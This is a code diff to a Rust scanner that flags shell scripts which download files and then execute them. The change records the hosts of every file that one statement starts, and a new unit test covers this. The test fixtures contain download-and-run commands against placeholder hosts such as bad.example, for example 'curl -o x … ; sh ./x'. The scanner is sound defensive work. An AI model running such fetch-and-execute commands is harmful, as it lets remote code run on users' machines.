@@ -227,12 +227,22 @@ fn find(text: &str, path: &str) -> Vec<ScriptFinding> {
                     hosts
                 },
             );
-        } else if let Some(hosts) = started_files(&statement).find_map(|file| downloads.get(file)) {
-            let hosts = hosts.as_ref().map_or_else(
-                || all_hosts.clone(),
-                |hosts| hosts.iter().take(MAX_HOSTS).cloned().collect(),
-            );
-            add(ScriptRule::DownloadExecute, hosts);
+        } else {
+            // One statement can start more than one downloaded file.
+            let mut started = started_files(&statement)
+                .filter_map(|file| downloads.get(file))
+                .peekable();
+            if started.peek().is_some() {
+                let hosts: Option<Vec<&BTreeSet<String>>> = started.map(Option::as_ref).collect();
+                let hosts = hosts.map_or_else(
+                    || all_hosts.clone(),
+                    |hosts| {
+                        let hosts: BTreeSet<&String> = hosts.into_iter().flatten().collect();
+                        hosts.into_iter().take(MAX_HOSTS).cloned().collect()
+                    },
+                );
+                add(ScriptRule::DownloadExecute, hosts);
+            }
         }
         if is_decoder(&statement, &words) && starts_output {
             add(ScriptRule::DecodeExecute, Vec::new());
@@ -525,6 +535,16 @@ mod tests {
     fn a_second_download_to_the_same_file_does_not_hide_the_first_host() {
         let findings = find(
             "curl -o x https://bad.example/x\ncurl -o x https://good.example/x\nsh ./x\n",
+            "sample",
+        );
+        assert_eq!(findings.len(), 1);
+        assert_eq!(findings[0].hosts, ["bad.example", "good.example"]);
+    }
+
+    #[test]
+    fn a_statement_that_starts_two_files_has_the_hosts_of_both() {
+        let findings = find(
+            "curl -o bad https://bad.example/x\ncurl -o good https://good.example/x\nsh good; sh bad\n",
             "sample",
         );
         assert_eq!(findings.len(), 1);
